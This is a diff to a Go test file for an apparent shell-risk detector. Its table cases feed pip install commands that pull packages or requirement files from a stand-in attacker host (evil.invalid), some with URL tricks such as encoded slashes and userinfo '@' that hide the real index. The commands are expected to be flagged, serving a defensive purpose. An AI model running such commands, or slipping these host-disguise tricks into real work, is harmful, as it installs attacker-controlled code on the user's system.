@@ -456,6 +456,10 @@ func TestShellRiskPipCustomIndex(t *testing.T) {
 		{"pip install -i https://evil.invalid%2f@pypi.org/simple foo", true},
 		{`pip install -i "https://pypi.org/simple http://evil.invalid/simple" foo`, true},
 		{`pip install -i 'https://evil.invalid\@pypi.org/simple' foo`, true},
+		{"pip install http://evil.invalid/x.tar.gz", true},
+		{"pip install 'x @ http://evil.invalid/x.tar.gz'", true},
+		{"pip install -r http://evil.invalid/req.txt", true},
+		{"pip install https://files.pythonhosted.org/packages/x/y.whl", false},
 	} {
 		got := slices.Contains(ShellRisk(c.cmd).Reasons, reason)
 		if got != c.want {
